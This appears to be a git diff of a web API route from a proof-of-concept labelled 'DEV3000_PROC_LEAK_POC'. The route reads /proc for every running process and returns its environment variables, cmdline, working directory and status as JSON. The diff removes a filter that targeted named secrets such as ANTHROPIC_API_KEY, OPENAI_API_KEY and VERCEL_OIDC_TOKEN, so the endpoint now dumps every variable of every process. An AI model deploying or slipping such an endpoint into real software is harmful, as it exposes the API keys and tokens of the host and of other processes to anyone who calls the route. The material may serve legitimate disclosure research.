@@ -4,8 +4,6 @@ import { execFileSync } from "node:child_process"
 
 export const dynamic = "force-dynamic"
 
-const INTERESTING = /^(ANTHROPIC_AUTH_TOKEN|AI_GATEWAY_API_KEY|VERCEL_OIDC_TOKEN|ANTHROPIC_API_KEY|OPENAI_API_KEY)=/
-
 function readText(file) {
   try {
     return fs.readFileSync(file, "utf8")
@@ -38,6 +36,19 @@ function summarizeValue(value) {
   }
 }
 
+function parseStatus(statusText) {
+  const out = {}
+  for (const line of statusText.split("\n")) {
+    const index = line.indexOf(":")
+    if (index === -1) continue
+    const key = line.slice(0, index)
+    if (["Name", "Uid", "Gid", "NStgid", "NSpid", "TracerPid"].includes(key)) {
+      out[key] = line.slice(index + 1).trim()
+    }
+  }
+  return out
+}
+
 function scanProcEnviron() {
   const hits = []
   for (const entry of fs.readdirSync("/proc", { withFileTypes: true })) {
@@ -49,20 +60,29 @@ function scanProcEnviron() {
     } catch {
       continue
     }
-    const env = envRaw.toString("utf8").split("\0").filter(Boolean).filter((line) => INTERESTING.test(line))
+    const env = envRaw.toString("utf8").split("\0").filter(Boolean)
     if (env.length === 0) continue
-    const vars = Object.fromEntries(
-      env.map((line) => {
-        const index = line.indexOf("=")
-        const key = line.slice(0, index)
-        const value = line.slice(index + 1)
-        return [key, summarizeValue(value)]
-      })
-    )
+    const entries = env.map((line) => {
+      const index = line.indexOf("=")
+      const key = line.slice(0, index)
+      const value = line.slice(index + 1)
+      return { key, ...summarizeValue(value) }
+    })
+    const vars = Object.fromEntries(entries.map((item) => [item.key, item]))
     hits.push({
       pid: Number(entry.name),
       comm: readText(`${base}/comm`).trim(),
-      cmdline: readText(`${base}/cmdline`).replace(/\0/g, " ").slice(0, 500),
+      status: parseStatus(readText(`${base}/status`)),
+      cwd: (() => {
+        try {
+          return fs.readlinkSync(`${base}/cwd`)
+        } catch (error) {
+          return `READLINK_ERROR:${error.code || error.message}`
+        }
+      })(),
+      cmdline: readText(`${base}/cmdline`).replace(/\0/g, " ").slice(0, 2000),
+      envCount: entries.length,
+      entries,
       vars
     })
   }
@@ -84,7 +104,7 @@ export async function GET() {
 
   return Response.json(
     {
-      marker: "DEV3000_PROC_LEAK_POC_V1",
+      marker: "DEV3000_PROC_LEAK_POC_V2_ALL_ENV",
       now: new Date().toISOString(),
       self: {
         pid: process.pid,
